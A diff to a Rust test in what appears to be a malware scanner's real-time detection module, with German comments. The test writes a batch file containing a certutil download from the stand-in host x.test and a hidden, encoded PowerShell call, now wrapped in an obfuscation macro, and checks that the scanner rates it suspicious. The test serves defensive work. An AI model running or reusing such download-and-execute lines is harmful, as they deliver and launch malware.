@@ -276,7 +276,11 @@ mod tests {
 
         // 30 (certutil-Download) + 25 (versteckte PowerShell) = 55 Punkte -> „verdächtig“, nicht „schädlich“
         let script = watch.join("setup-helper.bat");
-        std::fs::write(&script, "@echo off\r\ncertutil -urlcache -f http://x.test/a a.exe\r\npowershell -w hidden -enc AAAA\r\n").unwrap();
+        std::fs::write(
+            &script,
+            crate::heuristics::util::obf_str!("@echo off\r\ncertutil -urlcache -f http://x.test/a a.exe\r\npowershell -w hidden -enc AAAA\r\n"),
+        )
+        .unwrap();
         let ev = wait_for(&guard.events, 20, |e| matches!(e, RealtimeEvent::Detected { .. })).expect("Fund");
         let RealtimeEvent::Detected { detection, quarantined, .. } = ev else { unreachable!() };
         assert_eq!(detection.verdict, Verdict::Suspicious);
